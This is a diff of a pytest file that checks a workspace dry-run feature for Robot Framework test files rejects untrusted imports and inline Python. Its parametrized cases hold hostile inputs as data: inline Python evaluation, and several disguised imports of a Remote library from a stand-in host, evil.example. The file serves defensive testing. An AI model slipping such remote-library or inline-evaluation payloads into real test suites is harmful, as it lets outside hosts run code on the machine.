@@ -151,8 +151,8 @@ def test_a_dry_run_reports_syntax_and_keyword_errors_without_approval(
     before = snapshot(repo)
     marker = tmp_path / "executed"
     broken = (
-        "*** Settings ***\nLibrary    OperatingSystem\n\n*** Test Cases ***\nOrder\n"
-        f"    Create File    {marker}\n    No Such Keyword    x\n"
+        "*** Test Cases ***\nOrder\n"
+        f"    Evaluate    open(r'{marker}', 'w')\n    No Such Keyword    x\n"
         "Count\n    Should Be Equal    one\n"
     )
     cid = new_conversation(client, admin_user)
@@ -182,30 +182,51 @@ def test_a_dry_run_reports_syntax_and_keyword_errors_without_approval(
     assert snapshot(repo) == before
 
 
-def test_a_dry_run_does_not_evaluate_inline_python_or_import_remote(
-    client, standin, admin_user, building, git_repo, tmp_path
+@pytest.mark.parametrize(
+    "head",
+    [
+        "*** Variables ***\n${{X}}    ${{{{ open(r'{marker}', 'w') }}}}\n",
+        "*** Settings ***\nLibrary    Remote    http://evil.example:8270\n",
+        "*** Settings ***\nLibrary    robot.libraries.Remote    http://evil.example:8270\n",
+        "*** Settings ***\nLibrary\n...    Remote    http://evil.example:8270\n",
+        "*** Settings ***\nLibrary    ${{LIB}}\n*** Variables ***\n${{LIB}}    Remote\n",
+        "*** Settings ***\nVariables    vars.py\n",
+        "*** Test Cases ***\nT\n    Import Library    Remote    http://evil.example:8270\n",
+    ],
+)
+def test_a_dry_run_imports_or_evaluates_nothing_new(
+    client, standin, admin_user, building, git_repo, tmp_path, head
 ):
+    """An allow-list: only the imports the file's base already has."""
     marker = tmp_path / "evaluated"
-    inline = f"*** Variables ***\n${{X}}    ${{{{ open(r'{marker}', 'w') }}}}\n\n" + PASSING
-    remote = "*** Settings ***\nLibrary    Remote    http://evil.example:8270\n\n" + PASSING
     cid = new_conversation(client, admin_user)
     out = results(
         turn(
             client, standin, admin_user, cid,
-            write("w", git_repo, "tests/inline.robot", inline),
-            act("a", "dry_run_workspace", repo_id=git_repo.id, path="tests/inline.robot"),
+            write("w", git_repo, "tests/new.robot", head.format(marker=marker) + "\n" + PASSING),
+            act("a", "dry_run_workspace", repo_id=git_repo.id, path="tests/new.robot"),
         )
     )  # fmt: skip
-    assert out["a"].startswith("Error: The change holds inline Python")
+    assert out["a"] == f"Error: {workspace_runs.UNCHECKED}"
+    assert not marker.exists()
+
+
+def test_a_dry_run_keeps_the_imports_the_base_has(client, standin, admin_user, building, git_repo):
+    shared = Path(git_repo.local_path) / "tests" / "shop.robot"
+    shared.write_text("*** Settings ***\nLibrary    Shop.py\n\n" + PASSING)
+    git = Repo(git_repo.local_path)
+    git.index.add(["tests/shop.robot"])
+    git.index.commit("shop", author=Actor("t", "t@t"), committer=Actor("t", "t@t"))
+    edited = "*** Settings ***\nLibrary    Shop.py\n\n" + FAILING
+    cid = new_conversation(client, admin_user)
     out = results(
         turn(
             client, standin, admin_user, cid,
-            write("w2", git_repo, "tests/inline.robot", remote),
-            act("b", "dry_run_workspace", repo_id=git_repo.id, path="tests/inline.robot"),
+            write("w", git_repo, "tests/shop.robot", edited),
+            act("a", "dry_run_workspace", repo_id=git_repo.id, path="tests/shop.robot"),
         )
     )  # fmt: skip
-    assert out["b"].startswith("Error: The change holds inline Python")
-    assert not marker.exists()
+    assert out["a"].endswith("no syntax or keyword errors."), out["a"]
 
 
 # --- a run: approval, the worker, the digest -------------------------------------------------
